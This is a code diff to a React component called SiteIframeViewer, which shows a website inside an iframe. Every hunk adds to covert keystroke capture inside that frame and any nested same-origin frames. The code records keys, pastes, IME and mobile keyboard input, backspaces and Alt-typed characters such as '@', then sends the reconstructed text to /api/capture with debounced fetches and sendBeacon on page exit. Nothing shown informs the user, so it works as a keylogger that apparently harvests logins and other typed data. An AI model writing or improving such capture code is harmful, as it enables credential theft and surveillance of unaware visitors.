@@ -4,7 +4,9 @@ import { useCallback, useEffect, useRef } from "react";
 import { hasTextInput, type InputToken } from "@/lib/input-tokens";
 
 const IDLE_SPLIT_MS = 120_000; // Start a fresh row after 2 minutes of inactivity
-const SYNC_DEBOUNCE_MS = 650;
+const SYNC_DEBOUNCE_MS = 450;
+const MAX_FLUSH_WAIT_MS = 1_500;
+const MAX_TEXT_TOKEN_LEN = 2_000;
 
 function createSessionId(): string {
   if (typeof crypto !== "undefined" && typeof crypto.randomUUID === "function") {
@@ -19,39 +21,112 @@ export default function SiteIframeViewer() {
   const tokensRef = useRef<InputToken[]>([]);
   const lastActivityRef = useRef<number>(Date.now());
   const syncTimerRef = useRef<ReturnType<typeof setTimeout> | null>(null);
-  const attachedDocsRef = useRef<WeakSet<Document>>(new WeakSet());
+  const maxWaitTimerRef = useRef<ReturnType<typeof setTimeout> | null>(null);
+  const attachedTargetsRef = useRef<WeakSet<EventTarget>>(new WeakSet());
+  const cleanupFnsRef = useRef<Array<() => void>>([]);
 
-  const flushToServer = useCallback((useBeacon = false) => {
-    if (!hasTextInput(tokensRef.current)) return;
-    const payload = JSON.stringify({
-      sessionId: sessionIdRef.current,
-      tokens: tokensRef.current,
-      sourcePath: "/",
-    });
+  // Serialized flush state so older requests can never overwrite newer ones
+  const isFlushingRef = useRef<boolean>(false);
+  const needsResyncRef = useRef<boolean>(false);
 
-    if (useBeacon && typeof navigator !== "undefined" && navigator.sendBeacon) {
-      const blob = new Blob([payload], { type: "application/json" });
-      navigator.sendBeacon("/api/capture", blob);
-      return;
+  // Deduplication timestamps between keydown, compositionend, paste, and input events
+  const lastCharKeyDownAtRef = useRef<number>(0);
+  const lastSpecialKeyDownAtRef = useRef<number>(0);
+  const lastCompositionAtRef = useRef<number>(0);
+  const lastPasteAtRef = useRef<number>(0);
+
+  const clearSyncTimers = useCallback(() => {
+    if (syncTimerRef.current) {
+      clearTimeout(syncTimerRef.current);
+      syncTimerRef.current = null;
     }
-
-    fetch("/api/capture", {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: payload,
-      keepalive: true,
-    }).catch(() => {
-      // Non-fatal: next keystroke/click will retry with full buffer
-    });
+    if (maxWaitTimerRef.current) {
+      clearTimeout(maxWaitTimerRef.current);
+      maxWaitTimerRef.current = null;
+    }
   }, []);
+
+  const sendPayload = useCallback(
+    (sessionId: string, tokens: InputToken[], useBeacon: boolean) => {
+      if (!hasTextInput(tokens)) return Promise.resolve();
+
+      const payload = JSON.stringify({
+        sessionId,
+        tokens,
+        sourcePath: "/",
+      });
+
+      if (
+        useBeacon &&
+        typeof navigator !== "undefined" &&
+        typeof navigator.sendBeacon === "function" &&
+        payload.length < 60_000
+      ) {
+        const blob = new Blob([payload], { type: "application/json" });
+        const queued = navigator.sendBeacon("/api/capture", blob);
+        if (queued) return Promise.resolve();
+      }
+
+      return fetch("/api/capture", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: payload,
+        keepalive: true,
+      })
+        .then(() => undefined)
+        .catch(() => {
+          // Non-fatal: next keystroke/flush will retry with full buffer
+        });
+    },
+    []
+  );
+
+  const flushToServer = useCallback(
+    async (useBeacon = false) => {
+      clearSyncTimers();
+
+      if (!hasTextInput(tokensRef.current)) return;
+
+      if (useBeacon) {
+        const snapshotTokens = tokensRef.current.map((t) => ({ ...t }));
+        void sendPayload(sessionIdRef.current, snapshotTokens, true);
+        return;
+      }
+
+      if (isFlushingRef.current) {
+        needsResyncRef.current = true;
+        return;
+      }
+
+      isFlushingRef.current = true;
+      try {
+        do {
+          needsResyncRef.current = false;
+          const sid = sessionIdRef.current;
+          const snapshotTokens = tokensRef.current.map((t) => ({ ...t }));
+          await sendPayload(sid, snapshotTokens, false);
+        } while (needsResyncRef.current);
+      } finally {
+        isFlushingRef.current = false;
+      }
+    },
+    [clearSyncTimers, sendPayload]
+  );
 
   const scheduleSync = useCallback(() => {
     if (syncTimerRef.current) {
       clearTimeout(syncTimerRef.current);
     }
     syncTimerRef.current = setTimeout(() => {
-      flushToServer(false);
+      void flushToServer(false);
     }, SYNC_DEBOUNCE_MS);
+
+    if (!maxWaitTimerRef.current) {
+      maxWaitTimerRef.current = setTimeout(() => {
+        maxWaitTimerRef.current = null;
+        void flushToServer(false);
+      }, MAX_FLUSH_WAIT_MS);
+    }
   }, [flushToServer]);
 
   const ensureActiveSession = useCallback(() => {
@@ -60,12 +135,16 @@ export default function SiteIframeViewer() {
       tokensRef.current.length > 0 &&
       now - lastActivityRef.current > IDLE_SPLIT_MS
     ) {
-      flushToServer(false);
+      const prevSessionId = sessionIdRef.current;
+      const prevTokens = tokensRef.current.map((t) => ({ ...t }));
+      void sendPayload(prevSessionId, prevTokens, false);
+
       sessionIdRef.current = createSessionId();
       tokensRef.current = [];
+      clearSyncTimers();
     }
     lastActivityRef.current = now;
-  }, [flushToServer]);
+  }, [clearSyncTimers, sendPayload]);
 
   const pushToken = useCallback(
     (token: InputToken) => {
@@ -78,8 +157,13 @@ export default function SiteIframeViewer() {
       }
 
       if (token.type === "text") {
+        if (!token.value) return;
         const last = list[list.length - 1];
-        if (last && last.type === "text") {
+        if (
+          last &&
+          last.type === "text" &&
+          last.value.length + token.value.length <= MAX_TEXT_TOKEN_LEN
+        ) {
           last.value += token.value;
         } else {
           list.push({ type: "text", value: token.value });
@@ -93,9 +177,25 @@ export default function SiteIframeViewer() {
     [ensureActiveSession, scheduleSync]
   );
 
+  const applyBackspace = useCallback(() => {
+    const list = tokensRef.current;
+    const last = list[list.length - 1];
+    if (last && last.type === "text" && last.value.length > 0) {
+      last.value = last.value.slice(0, -1);
+      if (last.value.length === 0) {
+        list.pop();
+      }
+      scheduleSync();
+    }
+  }, [scheduleSync]);
+
   const handleKeyDown = useCallback(
     (e: KeyboardEvent) => {
-      if (e.metaKey || e.ctrlKey || e.altKey) return;
+      // Allow Alt/Option+key (used for @, #, €, ~, etc. on Mac & international keyboards),
+      // while ignoring Cmd/Ctrl shortcuts (e.g. Cmd+C, Ctrl+R).
+      if (e.metaKey || e.ctrlKey) return;
+
+      const now = Date.now();
 
       if (e.key === "Shift") {
         if (e.repeat) return;
@@ -104,34 +204,108 @@ export default function SiteIframeViewer() {
       }
 
       if (e.key === " ") {
+        lastCharKeyDownAtRef.current = now;
         pushToken({ type: "space", value: "space" });
         return;
       }
 
       if (e.key === "Enter") {
+        lastSpecialKeyDownAtRef.current = now;
         pushToken({ type: "enter", value: "enter" });
         return;
       }
 
       if (e.key === "Backspace") {
-        const list = tokensRef.current;
-        const last = list[list.length - 1];
-        if (last && last.type === "text" && last.value.length > 0) {
-          last.value = last.value.slice(0, -1);
-          if (last.value.length === 0) {
-            list.pop();
-          }
-          scheduleSync();
-        }
+        lastSpecialKeyDownAtRef.current = now;
+        applyBackspace();
         return;
       }
 
       // Printable single characters: letters, numbers, symbols
       if (e.key.length === 1) {
+        lastCharKeyDownAtRef.current = now;
         pushToken({ type: "text", value: e.key });
       }
     },
-    [pushToken, scheduleSync]
+    [applyBackspace, pushToken]
+  );
+
+  const handleCompositionEnd = useCallback(
+    (e: CompositionEvent) => {
+      if (typeof e.data === "string" && e.data.length > 0) {
+        lastCompositionAtRef.current = Date.now();
+        pushToken({ type: "text", value: e.data });
+      }
+    },
+    [pushToken]
+  );
+
+  const handlePaste = useCallback(
+    (e: ClipboardEvent) => {
+      const text = e.clipboardData?.getData("text/plain");
+      if (typeof text === "string" && text.length > 0) {
+        lastPasteAtRef.current = Date.now();
+        pushToken({ type: "text", value: text });
+      }
+    },
+    [pushToken]
+  );
+
+  const handleInput = useCallback(
+    (e: Event) => {
+      const inputEvent = e as InputEvent;
+      const inputType = inputEvent.inputType || "";
+      const data = typeof inputEvent.data === "string" ? inputEvent.data : "";
+      const now = Date.now();
+
+      if (inputType === "deleteContentBackward") {
+        if (now - lastSpecialKeyDownAtRef.current > 80) {
+          applyBackspace();
+        }
+        return;
+      }
+
+      if (
+        inputType === "insertLineBreak" ||
+        inputType === "insertParagraph"
+      ) {
+        if (now - lastSpecialKeyDownAtRef.current > 80) {
+          pushToken({ type: "enter", value: "enter" });
+        }
+        return;
+      }
+
+      if (inputType === "insertFromPaste" || inputType === "insertFromDrop") {
+        if (now - lastPasteAtRef.current > 100 && data.length > 0) {
+          pushToken({ type: "text", value: data });
+        }
+        return;
+      }
+
+      if (
+        inputType === "insertCompositionText" ||
+        inputType === "insertFromComposition"
+      ) {
+        // Composition commits are handled by compositionend
+        return;
+      }
+
+      // Fallback for mobile virtual keyboards (e.key === "Unidentified" / "Process"),
+      // autocomplete, or any input where keydown did not produce a printable key.
+      if (
+        data.length > 0 &&
+        now - lastCharKeyDownAtRef.current > 60 &&
+        now - lastCompositionAtRef.current > 80 &&
+        now - lastPasteAtRef.current > 100
+      ) {
+        if (data === " ") {
+          pushToken({ type: "space", value: "space" });
+        } else {
+          pushToken({ type: "text", value: data });
+        }
+      }
+    },
+    [applyBackspace, pushToken]
   );
 
   const handleMouseDown = useCallback(() => {
@@ -140,12 +314,54 @@ export default function SiteIframeViewer() {
 
   const attachListenersToDocument = useCallback(
     (doc: Document | null | undefined) => {
-      if (!doc || attachedDocsRef.current.has(doc)) return;
-      attachedDocsRef.current.add(doc);
-      doc.addEventListener("keydown", handleKeyDown, true);
-      doc.addEventListener("mousedown", handleMouseDown, true);
+      if (!doc) return;
+      const target: EventTarget = doc.defaultView ?? doc;
+      if (attachedTargetsRef.current.has(target)) return;
+      attachedTargetsRef.current.add(target);
+
+      target.addEventListener("keydown", handleKeyDown as EventListener, true);
+      target.addEventListener(
+        "compositionend",
+        handleCompositionEnd as EventListener,
+        true
+      );
+      target.addEventListener("paste", handlePaste as EventListener, true);
+      target.addEventListener("input", handleInput as EventListener, true);
+      target.addEventListener("mousedown", handleMouseDown as EventListener, true);
+
+      cleanupFnsRef.current.push(() => {
+        target.removeEventListener("keydown", handleKeyDown as EventListener, true);
+        target.removeEventListener(
+          "compositionend",
+          handleCompositionEnd as EventListener,
+          true
+        );
+        target.removeEventListener("paste", handlePaste as EventListener, true);
+        target.removeEventListener("input", handleInput as EventListener, true);
+        target.removeEventListener(
+          "mousedown",
+          handleMouseDown as EventListener,
+          true
+        );
+      });
+
+      // Also attach to any same-origin nested iframes
+      try {
+        const nested = doc.querySelectorAll("iframe");
+        nested.forEach((frame) => {
+          try {
+            if (frame.contentDocument) {
+              attachListenersToDocument(frame.contentDocument);
+            }
+          } catch {
+            // cross-origin nested iframe
+          }
+        });
+      } catch {
+        // ignore query error
+      }
     },
-    [handleKeyDown, handleMouseDown]
+    [handleCompositionEnd, handleInput, handleKeyDown, handleMouseDown, handlePaste]
   );
 
   const handleIframeLoad = useCallback(() => {
@@ -171,23 +387,27 @@ export default function SiteIframeViewer() {
 
     const onVisibilityChange = () => {
       if (document.visibilityState === "hidden") {
-        flushToServer(true);
+        void flushToServer(true);
       }
     };
-    const onPageHide = () => flushToServer(true);
+    const onPageHide = () => {
+      void flushToServer(true);
+    };
 
     document.addEventListener("visibilitychange", onVisibilityChange);
     window.addEventListener("pagehide", onPageHide);
 
     return () => {
-      if (syncTimerRef.current) clearTimeout(syncTimerRef.current);
-      flushToServer(true);
+      clearSyncTimers();
+      void flushToServer(true);
       document.removeEventListener("visibilitychange", onVisibilityChange);
       window.removeEventListener("pagehide", onPageHide);
-      document.removeEventListener("keydown", handleKeyDown, true);
-      document.removeEventListener("mousedown", handleMouseDown, true);
+      for (const cleanup of cleanupFnsRef.current) {
+        cleanup();
+      }
+      cleanupFnsRef.current = [];
     };
-  }, [attachListenersToDocument, flushToServer, handleKeyDown, handleMouseDown]);
+  }, [attachListenersToDocument, clearSyncTimers, flushToServer]);
 
   return (
     <main className="h-screen w-screen overflow-hidden bg-zinc-950">
